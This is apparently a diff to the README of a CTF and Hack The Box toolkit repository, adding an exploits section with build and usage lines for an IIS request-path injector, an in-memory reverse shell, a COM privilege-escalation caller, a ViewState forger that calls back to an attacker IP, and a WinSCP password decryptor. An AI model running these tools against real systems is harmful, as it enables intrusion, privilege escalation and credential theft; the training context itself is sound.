@@ -9,7 +9,7 @@ Scripts and payloads used in CTF and Hack The Box writeups. Each item was used i
 | `recon/` | Reconnaissance helpers |
 | `scripts/` | Credential and hive extraction helpers |
 | `payloads/` | C payloads used during exploitation |
-| `exploits/` | Per-target exploit code, currently empty |
+| `exploits/` | Per-target exploit code |
 
 ---
 
@@ -102,4 +102,49 @@ DLL sideload launcher for a 32-bit .NET service binary. On load it starts PowerS
 
 ```sh
 i686-w64-mingw32-gcc -shared -o version.dll versiondll.c -mwindows
+```
+
+---
+
+## Exploits
+
+### chain.sh
+
+NemesIIS (CVE-2026-142748) request path builder from the DarkTrust writeup (`exploits/windows/darktrust/`). Prints the raw path for the injected VB.NET statement.
+
+```sh
+./chain.sh <winsxs-dir> <statement> <nonce>
+```
+
+### W3wpShell.cs
+
+In-memory shell assembly for the NemesIIS initializer. Edit `Host` and `Port` to your listener before building.
+
+```sh
+mcs -sdk:4 -platform:anycpu -out:w3wp-shell.exe W3wpShell.cs
+```
+
+### trustfall.c
+
+Hand-written TrustFall (CVE-2026-88235) caller for the CBS servicing session COM class; `probe` checks activation, `copy` runs the `CopyData` manifest as LocalSystem.
+
+```sh
+x86_64-w64-mingw32-gcc -O2 -municode -o trustfall.exe trustfall.c -lole32
+```
+
+### forge_viewstate.py
+
+Standalone IIS2Bleed ViewState forge from the DarkTrust writeup (`exploits/windows/darktrust/`). Reads the page generator, fills the mscorlib-only `TypeConfuseDelegate` template, and signs with HMAC-SHA1 using the leaked validation key.
+
+```sh
+python3 forge_viewstate.py --target darktrust.htb --page /default.aspx \
+  --validation-key <hex> --lhost <attacker-ip> --lport 9297 --post
+```
+
+### winscp_decrypt.py
+
+WinSCP stored-password decryptor from the DarkTrust writeup (`exploits/windows/darktrust/`), no master password required.
+
+```sh
+python3 winscp_decrypt.py <host> <username> <hex_password>
 ```
